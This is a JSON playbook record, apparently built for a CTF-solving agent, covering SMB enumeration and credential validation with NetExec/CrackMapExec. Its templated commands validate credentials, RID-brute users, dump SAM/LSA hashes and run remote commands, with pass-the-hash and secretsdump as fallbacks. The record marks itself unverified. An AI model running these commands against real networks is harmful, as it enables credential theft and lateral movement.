@@ -1,0 +1,326 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "crackmapexec",
+    "cme",
+    "netexec",
+    "nxc"
+  ],
+  "related_techniques": [
+    "smb-enumeration",
+    "pass-the-hash"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Credential validation output",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Share/user enumeration or dumped hashes",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Valid credential confirmed",
+      "Shares/users enumerated",
+      "Hashes or command execution obtained"
+    ],
+    "artifacts": [
+      "nxc output",
+      "share listing"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "STATUS_LOGON_FAILURE on valid creds",
+      "likely_cause": "Domain vs local auth or lockout policy",
+      "alternative": "Add -d or --local-auth; check clock skew for Kerberos",
+      "next_technique": "kerberos-auth"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 5,
+    "max_minutes": 30,
+    "notes": "Fast once a credential is available."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-netexec-smb-enum",
+  "technique_id": "TECH-0E23842AB16BD549",
+  "name": "NetExec/CrackMapExec — SMB enumeration and credential validation",
+  "category": "active-directory",
+  "schema_category": "",
+  "subcategory": "crackmapexec",
+  "platform": "SMB/Windows networks",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "SMB",
+    "NTLM",
+    "Active Directory",
+    "Windows"
+  ],
+  "description": "Use NetExec (nxc) or CrackMapExec to validate credentials, enumerate shares/users/groups, dump SAM/LSA, and execute commands across SMB. A single tool covers spray, pass-the-hash, and lateral movement checks.",
+  "concept": "NetExec wraps SMB/WinRM/LDAP protocols with consistent credential flags, making credentialed enumeration and validation fast.",
+  "objective": "Validate credentials and enumerate an SMB host or domain with NetExec.",
+  "prerequisites": [],
+  "indicators": [
+    "SMB open with credentials or hashes",
+    "Need to triage many hosts",
+    "Domain user or local admin credential available"
+  ],
+  "flag_method": {
+    "method": "Read the flag from a writable share or via command execution.",
+    "location": "SMB share, user desktop, or DC SYSVOL.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "PTH uses -H with the NT hash, not the password.",
+    "--local-auth changes the credential context entirely.",
+    "RID brute works even with guest in some labs."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.694546+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "SMB 445 open",
+      "credential spray or PTH",
+      "share/user enumeration"
+    ],
+    "services": [
+      "smb"
+    ],
+    "os": "windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "validate",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Validate credentials",
+      "action": "Test the credential against SMB and note the ADMIN/guest markers.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+      "commands": [
+        {
+          "shell": "nxc smb {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+          "description": "",
+          "expected": "[+] with the account context and admin status."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "[+] with the account context and admin status.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try -H for pass-the-hash or --local-auth for local accounts.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "shares",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Enumerate shares and users",
+      "action": "List readable shares, RID-brute users, and logged-on users.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {target_ip} -u '{user}' -p '{pass}' --shares; nxc smb {target_ip} -u '{user}' -p '{pass}' --rid-brute 5000; nxc smb {target_ip} -u '{user}' -p '{pass}' --loggedon-users",
+      "commands": [
+        {
+          "shell": "nxc smb {target_ip} -u '{user}' -p '{pass}' --shares; nxc smb {target_ip} -u '{user}' -p '{pass}' --rid-brute 5000; nxc smb {target_ip} -u '{user}' -p '{pass}' --loggedon-users",
+          "description": "",
+          "expected": "Share list with READ/WRITE and enumerated accounts."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Share list with READ/WRITE and enumerated accounts.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --spider_plus to index readable files.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "dump",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Dump secrets where admin",
+      "action": "If the marker shows admin, dump SAM/LSA or run a command.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {target_ip} -u '{user}' -p '{pass}' --sam; nxc smb {target_ip} -u '{user}' -p '{pass}' --lsa; nxc smb {target_ip} -u '{user}' -p '{pass}' -x 'whoami /all'",
+      "commands": [
+        {
+          "shell": "nxc smb {target_ip} -u '{user}' -p '{pass}' --sam; nxc smb {target_ip} -u '{user}' -p '{pass}' --lsa; nxc smb {target_ip} -u '{user}' -p '{pass}' -x 'whoami /all'",
+          "description": "",
+          "expected": "Hashes or command output from the target."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Hashes or command output from the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use impacket-secretsdump if nxc modules are blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "validate",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Validate credentials",
+      "action": "Test the credential against SMB and note the ADMIN/guest markers.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+      "commands": [
+        {
+          "shell": "nxc smb {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+          "description": "",
+          "expected": "[+] with the account context and admin status."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "[+] with the account context and admin status.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try -H for pass-the-hash or --local-auth for local accounts.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "shares",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Enumerate shares and users",
+      "action": "List readable shares, RID-brute users, and logged-on users.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {target_ip} -u '{user}' -p '{pass}' --shares; nxc smb {target_ip} -u '{user}' -p '{pass}' --rid-brute 5000; nxc smb {target_ip} -u '{user}' -p '{pass}' --loggedon-users",
+      "commands": [
+        {
+          "shell": "nxc smb {target_ip} -u '{user}' -p '{pass}' --shares; nxc smb {target_ip} -u '{user}' -p '{pass}' --rid-brute 5000; nxc smb {target_ip} -u '{user}' -p '{pass}' --loggedon-users",
+          "description": "",
+          "expected": "Share list with READ/WRITE and enumerated accounts."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Share list with READ/WRITE and enumerated accounts.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --spider_plus to index readable files.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "dump",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Dump secrets where admin",
+      "action": "If the marker shows admin, dump SAM/LSA or run a command.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {target_ip} -u '{user}' -p '{pass}' --sam; nxc smb {target_ip} -u '{user}' -p '{pass}' --lsa; nxc smb {target_ip} -u '{user}' -p '{pass}' -x 'whoami /all'",
+      "commands": [
+        {
+          "shell": "nxc smb {target_ip} -u '{user}' -p '{pass}' --sam; nxc smb {target_ip} -u '{user}' -p '{pass}' --lsa; nxc smb {target_ip} -u '{user}' -p '{pass}' -x 'whoami /all'",
+          "description": "",
+          "expected": "Hashes or command output from the target."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Hashes or command output from the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use impacket-secretsdump if nxc modules are blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "nxc",
+    "crackmapexec",
+    "impacket",
+    "bloodhound"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:34:30.694853+00:00",
+  "updated_at": "2026-12-02T07:34:30.694861+00:00"
+}
